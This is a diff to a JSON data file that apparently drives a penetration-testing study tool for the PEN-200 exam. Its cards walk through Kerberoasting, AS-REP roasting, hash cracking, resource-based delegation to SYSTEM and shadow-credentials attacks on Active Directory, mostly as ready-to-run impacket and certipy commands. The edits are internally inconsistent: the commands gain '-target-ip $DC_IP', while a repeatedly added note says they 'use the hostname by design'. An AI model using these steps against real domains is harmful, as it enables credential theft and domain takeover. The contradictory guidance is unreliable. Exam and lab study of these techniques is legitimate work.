@@ -15693,13 +15693,13 @@
     "useWhen": "nxc_plus is missing or errors"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every service account. Needs nothing on the box. Crack with hashcat -m 13100",
     "section": "FROM KALI · domain user",
     "env": "kali"
    },
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -target-ip $DC_IP -request -format hashcat",
     "explanation": "AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200",
     "section": "FROM KALI · domain user",
     "env": "kali"
@@ -15724,7 +15724,7 @@
    }
   ],
   "expected": "local.txt prints as the user. cmdkey lists stored targets or says none. GetUserSPNs prints one $krb5tgs$ line per service account, or 'No entries found'. bloodhound-python writes a zip of JSON files. The spray prints [+] per host the account is valid on, (Pwn3d!) where it is admin.",
-  "interpretation": "Order matters by what the account IS. A LOCAL user has one host: flag, read what you can, then privesc on that host - nothing else exists for it. A DOMAIN user has the whole set: before escalating here, Kerberoast, roast, spray and collect, because the fastest route to admin on this box is often a different account that is already admin, and the fastest route to the DC is often not through this box at all. Then come back and escalate here with winPEAS and the privesc tab, and when you are admin, the local admin card takes over.",
+  "interpretation": "Order matters by what the account IS. A LOCAL user has one host: flag, read what you can, then privesc on that host - nothing else exists for it. A DOMAIN user has the whole set: before escalating here, Kerberoast, roast, spray and collect, because the fastest route to admin on this box is often a different account that is already admin, and the fastest route to the DC is often not through this box at all. Then come back and escalate here with winPEAS and the privesc tab, and when you are admin, the local admin card takes over.\n\nKerberos needs the hostname, not the IP: if a request fails with KRB_AP_ERR_SKEW or the TGT is refused, make sure $DC_HOST resolves (add a line to /etc/hosts if not) - these commands use the hostname by design.",
   "decision": [
    {
     "set": "done_find",
@@ -15867,7 +15867,8 @@
    },
    {
     "set": "done_none",
-    "when": "Searches completed and nothing usable turned up - a real result, move to another privesc vector."
+    "when": "no cmdkey entries, no autologon, no PSReadline leaks: credential hunt returned nothing - move on to Scheduled tasks, Services or Potatoes",
+    "next": "v3-sa-40"
    },
    {
     "set": "review",
@@ -16713,7 +16714,8 @@
    },
    {
     "set": "done_none",
-    "when": "whoami /groups shows only ordinary groups - no privileged-group vector, move on."
+    "when": "nothing exploitable in your groups (only Remote Management Users / standard aliases): move on to Potatoes (SeImpersonate) or winPEAS",
+    "next": "v3-sa-39"
    },
    {
     "set": "review",
@@ -17622,8 +17624,8 @@
    },
    {
     "set": "done_none",
-    "when": "netstat shows nothing bound only to localhost worth attacking - no hidden surface here. COMPLETE.",
-    "next": "v3-wpe-0"
+    "when": "no 127.0.0.1-only listeners here: services are already externally reachable - check whether OTHER hosts are unreachable from Kali (DC / member servers) and pivot through this box instead",
+    "next": "v3-pivot-0"
    },
    {
     "set": "review",
@@ -17824,7 +17826,7 @@
    },
    {
     "set": "done_none",
-    "when": "Every service checked is either non-writable, runs as your own/low privilege, or cannot be restarted - no service vector here. COMPLETE.",
+    "when": "no modifiable service binary or config for your user: move on to Potatoes or kernel exploits",
     "next": "v3-sa-39"
    },
    {
@@ -17941,8 +17943,8 @@
    },
    {
     "set": "done_none",
-    "when": "Unquoted paths exist but none has a writable intermediate directory, or the service runs as your own privilege - not exploitable. COMPLETE.",
-    "next": "v3-wpe-11"
+    "when": "no writable directory on any unquoted path (stock VMware / Edge false positives only): move on to Service misconfigurations",
+    "next": "v3-sa-38"
    },
    {
     "set": "review",
@@ -18133,7 +18135,8 @@
    },
    {
     "set": "done_none",
-    "when": "Tasks listed cleanly and none that run as a higher privilege point at a path you can write - no task vector here."
+    "when": "no writable scheduled task and no high-value Run-As SYSTEM paths your user can touch: move on to Service misconfigurations or Potatoes",
+    "next": "v3-sa-38"
    },
    {
     "set": "review",
@@ -21365,7 +21368,7 @@
   ],
   "commands": [
    {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP",
     "explanation": "Lists USER accounts with a registered SPN - the Kerberoast targets. No -request here: that is the Kerberoasting card"
    },
    {
@@ -21373,13 +21376,13 @@
     "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
    },
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -no-pass -format hashcat | grep -v 'KDC_ERR'",
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -target-ip $DC_IP -no-pass -format hashcat | grep -v 'KDC_ERR'",
     "explanation": "Which accounts have pre-auth disabled (AS-REP roastable). Enumeration only here - the request, crack ladder and what to do with the result live on the roasting cards",
     "env": "kali"
    }
   ],
   "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or \"No entries found!\". The export reports how many users it wrote. GetNPUsers then prints either $krb5asrep$ hashes, or one line per account explaining why not — \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" for normal accounts and KDC_ERR_CLIENT_REVOKED for disabled ones such as Guest and krbtgt.",
-  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. KDC_ERR_CLIENT_REVOKED is not a failure on your part — it means that account is disabled, which is normal for Guest, DefaultAccount and krbtgt. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
+  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. KDC_ERR_CLIENT_REVOKED is not a failure on your part — it means that account is disabled, which is normal for Guest, DefaultAccount and krbtgt. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.\n\nKerberos needs the hostname, not the IP: if a request fails with KRB_AP_ERR_SKEW or the TGT is refused, make sure $DC_HOST resolves (add a line to /etc/hosts if not) - these commands use the hostname by design.",
   "decision": [
    {
     "set": "done_find",
@@ -22422,7 +22425,7 @@
   "description": "The whole technique: request every SPN account's TGS, crack it escalating through rules, then cash the cracked service account in - Loot, spray, BloodHound - and use what its SPN says it runs.",
   "commands": [
    {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "Requests a TGS for every user account carrying an SPN and writes the hashes to kerberoast.txt. \"[-] CCache file is not found. Skipping...\" is normal - no Kerberos ticket is loaded, so it uses the password. A hash cred active turns this into -hashes :NT",
     "section": "REQUEST",
     "env": "kali"
@@ -22525,7 +22528,7 @@
     ]
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "The same roast with an NT hash instead of a password - a dumped hash you never cracked still asks the DC for every TGS (mentor session AD06)",
     "section": "REQUEST",
     "env": "kali",
@@ -22705,7 +22708,7 @@
     "explanation": "Writes every domain user to users.txt — paste it into the Loot spray list too, so the vault keeps the accounts you have no credential for"
    },
    {
-    "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asrep.txt",
+    "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -target-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asrep.txt",
     "explanation": "No credential needed - just names. -format hashcat matters, because the default output will not load into hashcat",
     "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    },
@@ -22766,7 +22769,7 @@
    }
   ],
   "expected": "For each name you get either a $krb5asrep$23$user@DOMAIN:... line, or \"User <name> doesn't have UF_DONT_REQUIRE_PREAUTH set\". Names that do not exist report KDC_ERR_C_PRINCIPAL_UNKNOWN. hashcat ends Cracked or Exhausted.",
-  "interpretation": "Mixing up the two Kerberos modes is the standard waste of time here: AS-REP hashes are 18200, Kerberoast hashes are 13100, and feeding one to the other gives a line-length error that looks like a corrupt file. The unauthenticated run needs no credential, so it is safe and cheap to do early, and its error lines are a free username validator: principal-unknown means the name does not exist, while \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" confirms a real account. Note the argument shapes differ between the two commands - domain.local/ with a trailing slash and no user for the unauthenticated run, domain.local/user:password for the credentialed one - and dropping that slash breaks the first. Accounts with pre-authentication disabled are rare and deliberate, so most domains return nothing here, and that is a complete finding rather than a failed check. If you do get a hash, it is only as good as the password behind it; an exhausted wordlist leaves you with a hash you cannot use for anything, since AS-REP material cannot be passed or relayed.",
+  "interpretation": "Mixing up the two Kerberos modes is the standard waste of time here: AS-REP hashes are 18200, Kerberoast hashes are 13100, and feeding one to the other gives a line-length error that looks like a corrupt file. The unauthenticated run needs no credential, so it is safe and cheap to do early, and its error lines are a free username validator: principal-unknown means the name does not exist, while \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" confirms a real account. Note the argument shapes differ between the two commands - domain.local/ with a trailing slash and no user for the unauthenticated run, domain.local/user:password for the credentialed one - and dropping that slash breaks the first. Accounts with pre-authentication disabled are rare and deliberate, so most domains return nothing here, and that is a complete finding rather than a failed check. If you do get a hash, it is only as good as the password behind it; an exhausted wordlist leaves you with a hash you cannot use for anything, since AS-REP material cannot be passed or relayed.\n\nKerberos needs the hostname, not the IP: if a request fails with KRB_AP_ERR_SKEW or the TGT is refused, make sure $DC_HOST resolves (add a line to /etc/hosts if not) - these commands use the hostname by design.",
   "decision": [
    {
     "set": "done_find",
@@ -22788,7 +22791,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -request",
+    "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP -request",
     "explanation": "The credentialed version: it enumerates candidate accounts from the directory instead of from your list",
     "note": "Use this in place of the users.txt run once you hold any domain credential - it covers accounts your name list never guessed."
    }
@@ -23355,7 +23358,7 @@
     "explanation": "Create a computer account you know the password for. This is the principal you will delegate FROM, and it works because MachineAccountQuota defaults to 10 for ordinary users"
    },
    {
-    "cmd": "python3 /usr/share/doc/python3-impacket/examples/rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP",
+    "cmd": "python3 /usr/share/doc/python3-impacket/examples/rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP",
     "explanation": "Write the delegation attribute on the target so your fake computer is allowed to act on behalf of others to it. TARGET$ is the victim computer — note the trailing dollar on both names"
    },
    {
@@ -23419,7 +23422,7 @@
    }
   ],
   "expected": "addcomputer prints 'Successfully added machine account FAKECOMP$ with password Password123!'. The RBCD write prints that the delegation rights were set and lists the principals now allowed to act on behalf of other identities. getST prints the S4U2Self and S4U2Proxy exchanges and saves Administrator@cifs_target.domain.local@DOMAIN.LOCAL.ccache. psexec returns nt authority\\system on the target.",
-  "interpretation": "This is the most reliable modern escalation on an exam box because it needs no CVE, only a misconfigured ACL, but it has four separate places to fail and the error messages are not obvious. First, account creation. MachineAccountQuota defaults to 10, but a hardened domain sets it to 0, and then addcomputer fails with a quota error — in that case you need a computer account you already own, which an LSA dump or a shadow-credentials attack can give you. Second, the attribute write. Access denied here means the ACL edge is not what BloodHound suggested, usually because it is inherited through a group you are not in. Third, the impersonation. Accounts that are marked sensitive and cannot be delegated, or that sit in Protected Users, cannot be impersonated — Administrator is often one of them, so if S4U2Proxy refuses, try another privileged user before concluding the delegation write failed. Fourth, the ticket use. Kerberos needs the exact FQDN that appears in the SPN you requested, resolvable to the right host, and a clock within five minutes of the DC. Two scoping points. The access you gain is SYSTEM on that one computer, not domain-wide, so the question after this is what credentials live on that host. And note the direction of the attribute: you write it on the TARGET, naming your controlled account as the one allowed to act — getting it backwards produces a write that succeeds and a delegation that does nothing. Clean up: the fake computer account and the delegation attribute are both persistent changes to the domain, so record them.",
+  "interpretation": "This is the most reliable modern escalation on an exam box because it needs no CVE, only a misconfigured ACL, but it has four separate places to fail and the error messages are not obvious. First, account creation. MachineAccountQuota defaults to 10, but a hardened domain sets it to 0, and then addcomputer fails with a quota error — in that case you need a computer account you already own, which an LSA dump or a shadow-credentials attack can give you. Second, the attribute write. Access denied here means the ACL edge is not what BloodHound suggested, usually because it is inherited through a group you are not in. Third, the impersonation. Accounts that are marked sensitive and cannot be delegated, or that sit in Protected Users, cannot be impersonated — Administrator is often one of them, so if S4U2Proxy refuses, try another privileged user before concluding the delegation write failed. Fourth, the ticket use. Kerberos needs the exact FQDN that appears in the SPN you requested, resolvable to the right host, and a clock within five minutes of the DC. Two scoping points. The access you gain is SYSTEM on that one computer, not domain-wide, so the question after this is what credentials live on that host. And note the direction of the attribute: you write it on the TARGET, naming your controlled account as the one allowed to act — getting it backwards produces a write that succeeds and a delegation that does nothing. Clean up: the fake computer account and the delegation attribute are both persistent changes to the domain, so record them.\n\nKerberos needs the hostname, not the IP: if a request fails with KRB_AP_ERR_SKEW or the TGT is refused, make sure $DC_HOST resolves (add a line to /etc/hosts if not) - these commands use the hostname by design.",
   "decision": [
    {
     "set": "done_find",
@@ -23460,7 +23463,7 @@
   "description": "If you have GenericWrite on a computer or user, add shadow credentials (msDS-KeyCredentialLink) to authenticate as that account.",
   "commands": [
    {
-    "cmd": "certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP",
+    "cmd": "certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP -target-ip $DC_IP",
     "explanation": "certipy does the whole chain: writes a key credential onto the target, authenticates with it over PKINIT, reads back the NT hash, then removes what it added. 'targetcomputer$' is a placeholder — note the trailing dollar for a computer account"
    }
   ],
@@ -23515,7 +23518,7 @@
    }
   ],
   "expected": "certipy shadow auto prints a sequence: saving the certificate, authenticating as the target, then 'Got hash for targetcomputer$@domain.local: aad3b4...:<nthash>', and finally that it restored the original msDS-KeyCredentialLink value. pywhisker --action add prints the generated device ID and the path and password of the .pfx it wrote.",
-  "interpretation": "This is the quiet alternative to a password reset: you never change the target's password, so nothing breaks for its legitimate user or service, and the access is reversible. That makes it the preferred ACL abuse when you have the choice. The hard precondition is PKINIT, and it is the thing that most often makes this fail in a lab that has no certificate authority. If the domain has no AD CS, the DC has no certificate, PKINIT is unavailable, and the write will succeed while the authentication step fails — read that as 'no PKINIT', not as 'the write right was wrong'. certipy's error at that point mentions the KDC having no certificate or the PKINIT exchange failing, which is a different error from an LDAP access denied. Know what the hash buys you. For a computer account, the NT hash lets you ask for tickets as that machine, which is useful for RBCD and for silver tickets to its own services, but it is not a shell on that host. For a user account the hash is straightforwardly reusable with pass-the-hash. Access denied on the write means the edge is not what you thought — re-read the BloodHound path including intermediate group memberships. And the attribute is multi-valued, so an existing Windows Hello entry does not block you; equally, your entry stays until something removes it, which is why the auto mode's restore step and the pywhisker remove command matter.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.",
+  "interpretation": "This is the quiet alternative to a password reset: you never change the target's password, so nothing breaks for its legitimate user or service, and the access is reversible. That makes it the preferred ACL abuse when you have the choice. The hard precondition is PKINIT, and it is the thing that most often makes this fail in a lab that has no certificate authority. If the domain has no AD CS, the DC has no certificate, PKINIT is unavailable, and the write will succeed while the authentication step fails — read that as 'no PKINIT', not as 'the write right was wrong'. certipy's error at that point mentions the KDC having no certificate or the PKINIT exchange failing, which is a different error from an LDAP access denied. Know what the hash buys you. For a computer account, the NT hash lets you ask for tickets as that machine, which is useful for RBCD and for silver tickets to its own services, but it is not a shell on that host. For a user account the hash is straightforwardly reusable with pass-the-hash. Access denied on the write means the edge is not what you thought — re-read the BloodHound path including intermediate group memberships. And the attribute is multi-valued, so an existing Windows Hello entry does not block you; equally, your entry stays until something removes it, which is why the auto mode's restore step and the pywhisker remove command matter.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.\n\nKerberos needs the hostname, not the IP: if a request fails with KRB_AP_ERR_SKEW or the TGT is refused, make sure $DC_HOST resolves (add a line to /etc/hosts if not) - these commands use the hostname by design.",
   "decision": [
    {
     "set": "done_find",
@@ -29207,13 +29210,13 @@
     "explanation": "SAM, LSA secrets and DCC2 remotely; on a DC, every domain hash (DCSync)"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every SPN account"
    }
   ],
   "alternatives": [
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat",
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -dc-ip $DC_IP -target-ip $DC_IP -usersfile users.txt -no-pass -format hashcat",
     "explanation": "AS-REP roast without a credential"
    },
    {
@@ -29254,7 +29257,8 @@
   "seeAlso": [],
   "links": [],
   "tools": [],
-  "mine": false
+  "mine": false,
+  "interpretation": "Kerberos needs the hostname, not the IP: if a request fails with KRB_AP_ERR_SKEW or the TGT is refused, make sure $DC_HOST resolves (add a line to /etc/hosts if not) - these commands use the hostname by design."
  },
  {
   "id": "v4-tool-hydra",
